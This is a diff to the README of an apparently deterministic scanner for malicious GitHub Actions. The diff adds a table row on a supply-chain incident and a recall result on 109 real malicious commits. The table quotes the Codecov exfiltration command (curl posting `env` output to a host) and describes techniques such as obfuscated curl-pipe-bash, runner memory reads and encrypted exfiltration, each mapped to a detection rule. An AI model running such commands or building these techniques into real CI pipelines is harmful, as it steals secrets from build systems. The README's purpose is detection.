@@ -39,10 +39,16 @@ re-implement workflow misconfiguration checks (it only reports unpinned refs, as
 | **reviewdog/action-setup**, Mar 2025 | same payload, base64-encoded inside the composite action's `install.sh` and piped to `bash` | HIGH `base64_exec` + CRITICAL `runner_memory_read`, `runner_secret_dump` |
 | **Codecov bash uploader**, 2021 | `curl -d "$(git remote -v)<<<<<< ENV $(env)" https://<ip>/upload/v2` | CRITICAL `env_exfil` |
 | **ultralytics**, Dec 2024 | `${IFS}`/brace-obfuscated `curl \| bash`, hand-written cache-API writes with `ACTIONS_RUNTIME_TOKEN` (cache poisoning), XMRig | HIGH `shell_obfuscation`, `cache_api_direct`; CRITICAL `cryptominer` (all CRITICAL in a `post:` hook) |
+| **TeamPCP: trivy-action, setup-trivy, kics-github-action**, Mar 2026 | tags force-pushed to dangling commits; `entrypoint.sh` / `setup.sh` / composite `action.yaml` read `/proc/<pid>/environ` and `Runner.Worker` memory, wrap an AES session key with an embedded RSA public key (`openssl pkeyutl -encrypt -pubin`), POST the bundle to a typosquat domain, fall back to a new **public** repo + release asset | CRITICAL `runner_memory_read`, `secret_grep`, `encrypted_exfil`; HIGH `runner_proc_snoop`, `base64_exec`, `public_repo_drop` |
 | generic OIDC theft | `ACTIONS_ID_TOKEN_REQUEST_TOKEN` exchanged, token POSTed to a collector / unknown host | CRITICAL `oidc_exfil` / HIGH `oidc_offhost` |
 
 Every row has an inert canary fixture in `tests/fixtures/` (reserved hosts, `CANARY` paths,
-nothing format-valid).
+nothing format-valid). **And the rows above the Codecov line were checked against the real
+thing:** 109 real malicious commits (tj-actions, reviewdog, 73 trivy-action, setup-trivy, 33
+kics-github-action), fetched by SHA from GitHub or the Software Heritage archive and scanned
+statically - **109/109 HIGH+ (5/5 distinct payloads)**, including a held-out split scanned after
+the rules were frozen. Method, the honest caveats (only 5 distinct payloads, one technique
+family) and the manifest: **[RECALL.md](RECALL.md)**.
 
 ## What it flags
 
@@ -126,6 +132,8 @@ measured. No action in either set carried any of the incident shapes in code it 
 Fully deterministic, no LLM.
 
 **Full results: [FINDINGS.md](FINDINGS.md)** (method, noise taxonomy, what surfaced).
+v0.2.0 adds two rules after the real-malware replay ([RECALL.md](RECALL.md)); re-checked on 607
+re-fetched benign actions: HIGH+ 0 → 0, no result changed.
 
 ## Usage
 
